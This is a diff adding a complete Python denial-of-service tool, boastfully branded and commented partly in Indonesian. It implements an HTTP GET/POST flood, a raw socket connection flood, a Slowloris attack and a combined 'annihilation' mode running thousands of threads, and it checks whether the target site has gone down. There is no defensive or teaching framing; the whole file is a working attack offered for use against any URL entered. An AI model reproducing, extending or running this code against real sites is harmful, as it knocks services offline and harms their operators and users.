@@ -1,0 +1,407 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+# ULTIMATE DDOS - KILLER_VOIDS EDITION v888
+# MAKING WEBSITES CRY SINCE 2024
+
+import os
+import sys
+import socket
+import threading
+import random
+import time
+import ssl
+import requests
+from urllib.parse import urlparse
+import urllib3
+
+# Disable warnings
+urllib3.disable_warnings()
+
+# ==================== BADASS LOGO ====================
+def show_logo():
+    os.system('cls' if os.name == 'nt' else 'clear')
+    print("""\033[91m
+ ██╗  ██╗██╗██╗     ██╗     ███████╗██████╗ ██████╗     ██╗   ██╗ ██████╗ ██╗██████╗ ███████╗
+ ██║ ██╔╝██║██║     ██║     ██╔════╝██╔══██╗██╔══██╗    ██║   ██║██╔═══██╗██║██╔══██╗██╔════╝
+ █████╔╝ ██║██║     ██║     █████╗  ██████╔╝██║  ██║    ██║   ██║██║   ██║██║██║  ██║███████╗
+ ██╔═██╗ ██║██║     ██║     ██╔══╝  ██╔══██╗██║  ██║    ╚██╗ ██╔╝██║   ██║██║██║  ██║╚════██║
+ ██║  ██╗██║███████╗███████╗███████╗██║  ██║██████╔╝     ╚████╔╝ ╚██████╔╝██║██████╔╝███████║
+ ╚═╝  ╚═╝╚═╝╚══════╝╚══════╝╚══════╝╚═╝  ╚═╝╚═════╝       ╚═══╝   ╚═════╝ ╚═╝╚═════╝ ╚══════╝
+    \033[0m""")
+    print("\033[92m" + "═" * 70)
+    print("    KILLER VOIDS DDOS v888 | TANPA AMPUN | WEB DOWN DALAM 30 DETIK")
+    print("═" * 70 + "\033[0m")
+    print()
+
+# ==================== WEBSITE DOWN DETECTOR ====================
+def check_website_down(url):
+    """Check if website is really down"""
+    try:
+        headers = {'User-Agent': 'Mozilla/5.0'}
+        response = requests.get(url, headers=headers, timeout=10, verify=False)
+        return response.status_code != 200
+    except:
+        return True  # If we can't connect, it's probably down
+
+# ==================== NUKLEAR ATTACK MODULES ====================
+class WebsiteDestroyer:
+    def __init__(self, target_url, threads=1000, duration=300):
+        parsed = urlparse(target_url)
+        self.target_host = parsed.netloc
+        self.target_path = parsed.path if parsed.path else '/'
+        self.target_scheme = parsed.scheme if parsed.scheme else 'http'
+        self.threads = threads
+        self.duration = duration
+        self.is_attacking = False
+        self.requests_sent = 0
+        self.successful_hits = 0
+        
+        # Brutal headers
+        self.user_agents = [
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:120.0) Gecko/20100101 Firefox/120.0",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36 Edg/120.0.0.0",
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1"
+        ]
+        
+        # Heavy payloads
+        self.payloads = [
+            "GET {} HTTP/1.1\r\nHost: {}\r\nUser-Agent: {}\r\nAccept: */*\r\nAccept-Language: en-US,en;q=0.9\r\nConnection: keep-alive\r\n\r\n",
+            "POST {} HTTP/1.1\r\nHost: {}\r\nUser-Agent: {}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 1000\r\nConnection: keep-alive\r\n\r\ndata=" + "x" * 1000,
+            "GET {}?id=" + str(random.randint(1, 99999)) + " HTTP/1.1\r\nHost: {}\r\nUser-Agent: {}\r\nCache-Control: no-cache\r\nPragma: no-cache\r\n\r\n"
+        ]
+    
+    # [1] HTTP FLOOD SUPER BRUTAL
+    def http_brutal_flood(self):
+        """HTTP Flood yang bikin web server nangis"""
+        url = f"{self.target_scheme}://{self.target_host}{self.target_path}"
+        
+        while self.is_attacking:
+            try:
+                # Random headers setiap request
+                headers = {
+                    'User-Agent': random.choice(self.user_agents),
+                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8',
+                    'Accept-Language': 'en-US,en;q=0.5',
+                    'Accept-Encoding': 'gzip, deflate',
+                    'Connection': 'keep-alive',
+                    'Upgrade-Insecure-Requests': '1',
+                    'Cache-Control': 'no-cache',
+                    'Pragma': 'no-cache'
+                }
+                
+                # Random parameters untuk bypass cache
+                rand_param = f"?cache_bust={random.randint(1000000, 9999999)}"
+                
+                # Send request
+                if random.choice([True, False]):  # 50% GET, 50% POST
+                    response = requests.get(url + rand_param, headers=headers, timeout=3, verify=False)
+                else:
+                    response = requests.post(url, headers=headers, data={'data': 'x' * 1000}, timeout=3, verify=False)
+                
+                self.requests_sent += 1
+                if response.status_code == 200:
+                    self.successful_hits += 1
+                
+                # Live stats
+                if self.requests_sent % 50 == 0:
+                    print(f"\033[92m[HTTP] Sent: {self.requests_sent} | Hits: {self.successful_hits}\033[0m", end='\r')
+                    
+            except:
+                self.requests_sent += 1
+                continue
+    
+    # [2] SOCKET RAW FLOOD (Level: Nuclear)
+    def socket_raw_attack(self):
+        """Attack pakai socket raw, lebih rendah level tapi lebih mematikan"""
+        target_ip = socket.gethostbyname(self.target_host) if not self.target_host.replace('.', '').isdigit() else self.target_host
+        
+        while self.is_attacking:
+            try:
+                # Create multiple sockets
+                for _ in range(50):  # 50 connections per loop
+                    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    sock.settimeout(2)
+                    sock.connect((target_ip, 80 if self.target_scheme == 'http' else 443))
+                    
+                    # Send malformed request
+                    payload = random.choice(self.payloads).format(
+                        self.target_path + f"?rand={random.randint(1, 999999)}",
+                        self.target_host,
+                        random.choice(self.user_agents)
+                    )
+                    
+                    if self.target_scheme == 'https':
+                        context = ssl.create_default_context()
+                        sock = context.wrap_socket(sock, server_hostname=self.target_host)
+                    
+                    sock.send(payload.encode())
+                    self.requests_sent += 1
+                    
+                    # Keep socket alive sedikit
+                    time.sleep(0.1)
+                    sock.close()
+                    
+            except:
+                self.requests_sent += 1
+                continue
+    
+    # [3] SLOWLORIS EXTREME
+    def slowloris_extreme(self):
+        """Slowloris versi extreme, bikin server ngehang"""
+        target_ip = socket.gethostbyname(self.target_host) if not self.target_host.replace('.', '').isdigit() else self.target_host
+        sockets_list = []
+        
+        # Create initial connections
+        for i in range(500):  # 500 connections
+            if not self.is_attacking:
+                break
+            try:
+                sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                sock.settimeout(4)
+                sock.connect((target_ip, 80 if self.target_scheme == 'http' else 443))
+                
+                # Send incomplete request
+                sock.send(f"GET {self.target_path} HTTP/1.1\r\n".encode())
+                sock.send(f"Host: {self.target_host}\r\n".encode())
+                sock.send(f"User-Agent: {random.choice(self.user_agents)}\r\n".encode())
+                sockets_list.append(sock)
+                
+            except:
+                pass
+        
+        # Keep connections alive
+        while self.is_attacking and sockets_list:
+            for sock in sockets_list[:]:  # Copy list
+                try:
+                    # Send keep-alive headers slowly
+                    sock.send(f"X-{random.randint(1000, 9999)}: {random.randint(1000, 9999)}\r\n".encode())
+                    self.requests_sent += 1
+                except:
+                    sockets_list.remove(sock)
+            
+            print(f"\033[93m[SLOWLORIS] Active sockets: {len(sockets_list)}\033[0m", end='\r')
+            time.sleep(15)  # Very slow
+    
+    # [4] MIXED ATTACK (SEMUA METODE)
+    def mixed_annihilation(self):
+        """GABUNGAN SEMUA METODE - PALING MEMATIKAN"""
+        print("\033[91m[!] ACTIVATING ANNIHILATION MODE...\033[0m")
+        
+        # Start all attack methods
+        threads = []
+        
+        # HTTP Flood
+        for _ in range(self.threads // 3):
+            t = threading.Thread(target=self.http_brutal_flood)
+            t.daemon = True
+            t.start()
+            threads.append(t)
+        
+        # Socket Raw
+        for _ in range(self.threads // 3):
+            t = threading.Thread(target=self.socket_raw_attack)
+            t.daemon = True
+            t.start()
+            threads.append(t)
+        
+        # Slowloris
+        t = threading.Thread(target=self.slowloris_extreme)
+        t.daemon = True
+        t.start()
+        threads.append(t)
+        
+        # Wait for duration
+        start_time = time.time()
+        while self.is_attacking and (time.time() - start_time) < self.duration:
+            time.sleep(1)
+            elapsed = int(time.time() - start_time)
+            print(f"\033[96m[TIME] {elapsed}s | REQUESTS: {self.requests_sent:,}\033[0m", end='\r')
+            
+            # Auto-check jika website sudah down
+            if elapsed % 30 == 0:  # Check every 30 seconds
+                if check_website_down(f"{self.target_scheme}://{self.target_host}"):
+                    print(f"\n\033[91m[!] WEBSITE IS DOWN! ✓\033[0m")
+
+# ==================== MAIN MENU ====================
+def main_menu():
+    show_logo()
+    print("  \033[94m[1]\033[0m HTTP BRUTAL FLOOD (Langsung Down)")
+    print("  \033[94m[2]\033[0m SOCKET RAW ATTACK (Low Level)")
+    print("  \033[94m[3]\033[0m SLOWLORIS EXTREME (Bikin Hang)")
+    print("  \033[94m[4]\033[0m MIXED ANNIHILATION (SEMUA METODE)")
+    print("  \033[94m[5]\033[0m TEST WEBSITE STATUS")
+    print("  \033[94m[6]\033[0m EXIT")
+    print()
+    print("\033[93m" + "═" * 70 + "\033[0m")
+    print()
+
+def main():
+    try:
+        # Check dependencies
+        try:
+            import requests
+        except:
+            print("Installing requests...")
+            os.system("pip install requests > nul 2>&1" if os.name == 'nt' else "pip3 install requests > /dev/null 2>&1")
+        
+        main_menu()
+        
+        # Get target
+        target_url = input("\033[92m[?] Target URL (ex: http://example.com): \033[0m").strip()
+        if not target_url.startswith(('http://', 'https://')):
+            target_url = 'http://' + target_url
+        
+        # Validate URL
+        try:
+            parsed = urlparse(target_url)
+            if not parsed.netloc:
+                print("\033[91m[-] Invalid URL!\033[0m")
+                time.sleep(2)
+                return
+        except:
+            print("\033[91m[-] Invalid URL format!\033[0m")
+            time.sleep(2)
+            return
+        
+        # Get attack parameters
+        try:
+            threads = int(input("\033[92m[?] Threads (100-5000, default 1000): \033[0m") or "1000")
+            duration = int(input("\033[92m[?] Duration in seconds (default 300): \033[0m") or "300")
+        except:
+            print("\033[91m[-] Invalid number!\033[0m")
+            time.sleep(2)
+            return
+        
+        # Create attacker
+        attacker = WebsiteDestroyer(target_url, threads, duration)
+        
+        while True:
+            main_menu()
+            print(f"\033[95mTarget: {target_url}\033[0m")
+            print(f"\033[95mThreads: {threads} | Duration: {duration}s\033[0m")
+            print()
+            
+            choice = input("\033[92m[?] Select option: \033[0m").strip()
+            
+            if choice == "1":
+                print(f"\033[93m[+] Starting HTTP BRUTAL FLOOD...\033[0m")
+                print("\033[93m[+] Press Ctrl+C to stop\033[0m\n")
+                
+                attacker.is_attacking = True
+                attacker.requests_sent = 0
+                attacker.successful_hits = 0
+                
+                # Start threads
+                threads_list = []
+                for _ in range(min(threads, 1000)):
+                    t = threading.Thread(target=attacker.http_brutal_flood)
+                    t.daemon = True
+                    t.start()
+                    threads_list.append(t)
+                
+                try:
+                    time.sleep(duration)
+                except KeyboardInterrupt:
+                    print("\n\033[91m[!] Stopped by user\033[0m")
+                
+                attacker.is_attacking = False
+                time.sleep(2)
+                print(f"\033[92m[+] Attack finished. Total: {attacker.requests_sent:,} requests\033[0m")
+                input("\nPress Enter to continue...")
+                
+            elif choice == "2":
+                print(f"\033[93m[+] Starting SOCKET RAW ATTACK...\033[0m")
+                print("\033[93m[+] Press Ctrl+C to stop\033[0m\n")
+                
+                attacker.is_attacking = True
+                attacker.requests_sent = 0
+                
+                threads_list = []
+                for _ in range(min(threads, 800)):
+                    t = threading.Thread(target=attacker.socket_raw_attack)
+                    t.daemon = True
+                    t.start()
+                    threads_list.append(t)
+                
+                try:
+                    time.sleep(duration)
+                except KeyboardInterrupt:
+                    print("\n\033[91m[!] Stopped by user\033[0m")
+                
+                attacker.is_attacking = False
+                time.sleep(2)
+                print(f"\033[92m[+] Attack finished. Total: {attacker.requests_sent:,} raw packets\033[0m")
+                input("\nPress Enter to continue...")
+                
+            elif choice == "3":
+                print(f"\033[93m[+] Starting SLOWLORIS EXTREME...\033[0m")
+                print("\033[93m[+] Press Ctrl+C to stop\033[0m\n")
+                
+                attacker.is_attacking = True
+                attacker.requests_sent = 0
+                
+                t = threading.Thread(target=attacker.slowloris_extreme)
+                t.daemon = True
+                t.start()
+                
+                try:
+                    time.sleep(duration)
+                except KeyboardInterrupt:
+                    print("\n\033[91m[!] Stopped by user\033[0m")
+                
+                attacker.is_attacking = False
+                time.sleep(3)
+                print(f"\033[92m[+] Slowloris finished. Connections maintained\033[0m")
+                input("\nPress Enter to continue...")
+                
+            elif choice == "4":
+                print(f"\033[91m[!] ACTIVATING MIXED ANNIHILATION MODE...\033[0m")
+                print("\033[91m[!] THIS WILL BRING DOWN MOST WEBSITES\033[0m")
+                print("\033[93m[+] Press Ctrl+C to stop\033[0m\n")
+                
+                attacker.is_attacking = True
+                attacker.requests_sent = 0
+                attacker.successful_hits = 0
+                
+                # Start mixed attack
+                attacker.mixed_annihilation()
+                
+                attacker.is_attacking = False
+                time.sleep(2)
+                print(f"\n\033[92m[+] ANNIHILATION COMPLETE. Total: {attacker.requests_sent:,} requests\033[0m")
+                
+                # Final check
+                if check_website_down(target_url):
+                    print("\033[91m[+] WEBSITE STATUS: DOWN ✓\033[0m")
+                else:
+                    print("\033[93m[+] WEBSITE STATUS: STILL UP (But probably slow)\033[0m")
+                
+                input("\nPress Enter to continue...")
+                
+            elif choice == "5":
+                print(f"\033[93m[+] Testing {target_url} ...\033[0m")
+                if check_website_down(target_url):
+                    print("\033[91m[-] WEBSITE IS DOWN\033[0m")
+                else:
+                    print("\033[92m[+] WEBSITE IS UP\033[0m")
+                input("\nPress Enter to continue...")
+                
+            elif choice == "6":
+                print("\033[92m[+] Exiting... Stay underground.\033[0m")
+                sys.exit(0)
+                
+            else:
+                print("\033[91m[-] Invalid option!\033[0m")
+                time.sleep(1)
+                
+    except KeyboardInterrupt:
+        print("\n\033[91m[!] Program terminated\033[0m")
+        sys.exit(0)
+    except Exception as e:
+        print(f"\033[91m[ERROR] {e}\033[0m")
+        input("Press Enter to exit...")
+
+if __name__ == "__main__":
+    main()
